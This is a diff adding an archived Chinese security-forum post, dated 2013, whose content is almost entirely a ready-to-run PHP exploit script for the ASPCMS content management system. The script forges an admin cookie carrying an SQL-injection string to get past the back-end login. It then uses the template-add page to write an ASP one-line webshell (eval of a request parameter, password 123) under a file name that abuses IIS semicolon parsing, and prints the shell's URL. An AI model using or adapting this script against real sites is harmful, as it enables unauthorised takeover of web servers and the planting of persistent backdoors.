@@ -1,0 +1,190 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>ASPCMS绕过后台验证拿webshell【针对可绕过cookie的版本】</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>ASPCMS绕过后台验证拿webshell【针对可绕过cookie的版本】</h1>
+
+<div class="meta">
+
+作者：payload
+
+<br>
+
+发布时间：2013-05-10 12:21:15
+
+<br>
+
+浏览：4146
+
+&nbsp;&nbsp;
+
+评论：9
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">ASPCMS绕过后台验证拿webshell【针对可绕过cookie的版本】</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-05-10 12:21:15</span>
+<span class="meta_comments"><a href="articles-22792.html#comments">9</a></span>
+                        <span class="meta_author"><a href="members-profile-4768.html" title="payload" rel="author" class="article-meta-data"><i class="fa fa-user"></i>payload</a></span>
+                        <span class="meta_eyes">4146</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><div id="code0"><pre><code>&lt;?php <br>
+print_r('<br>
++---------------------------------------------------------------------------+<br>
+ASPCMS绕过后台验证拿webshell<br>
+说明:/templates/cn/html/c.asp;.js 密码123<br>
++---------------------------------------------------------------------------+<br>
+');<br>
+if ($argc &lt;2){<br>
+print_r('<br>
++---------------------------------------------------------------------------+<br>
+Usage: php '.$argv[0].' url path<br>
+Example:<br>
+php '.$argv[0].' localhost<br>
+php '.$argv[0].' localhost /admin%5Faspcms/<br>
++---------------------------------------------------------------------------+<br>
+');<br>
+exit;<br>
+}<br>
+error_reporting(7);<br>
+ini_set('max_execution_time', 0);<br>
+$url = $argv[1];<br>
+$path = $argv[2]?$argv[2]:'/admin%5Faspcms/';<br>
+$path = $path .'/_style/AspCms_TemplateAdd.asp?acttype=html&amp;action=add';<br>
+<br>
+$ret=exploit($url,$path);<br>
+$scan="添加成功";<br>
+if (strpos($ret,$scan)){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;echo "WEBSHELL已拿到\r\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;echo "http://$url/templates/cn/html/f.asp;.js";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;exit;<br>
+}<br>
+<br>
+function exploit($host,$path){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$pmsg="filename=f.asp%3B.js&amp;filetext=%3C%25eval+request%28%22123%22%29%25%3E";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$len=strlen($pmsg);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$payload ="POST $path HTTP/1.1\r\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$payload.="Host: $host\r\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$payload.="User-Agent: Mozilla/5.0 (Windows NT 5.1; rv:13.0) Gecko/20100101 Firefox/13.0.1\r\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$payload.="Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8\r\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$payload.="Accept-Language: en-us,en;q=0.5\r\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$payload.="Accept-Encoding:&nbsp;&nbsp;deflate\r\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$payload.="Connection: close\r\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$payload.="Cookie: adminName=admin;groupMenu=all;adminrand='or+loginname%3d'admin\r\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$payload.="Content-Type: application/x-www-form-urlencoded\r\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$payload.="Content-Length: $len\r\n\r\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$payload.=$pmsg;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$fp = fsockopen($host, 80);<br>
+&nbsp; &nbsp; fputs($fp, $payload);<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp; $resp = '';<br>
+<br>
+&nbsp; &nbsp; while ($fp &amp;&amp; !feof($fp))<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$resp .= fread($fp, 1024);<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp; return $resp;<br>
+ }<br>
+?&gt;</code></pre></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/47/68_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-4768.html"><span>payload</span></a><span class="posts">14篇文章</span><span class="posts">544篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
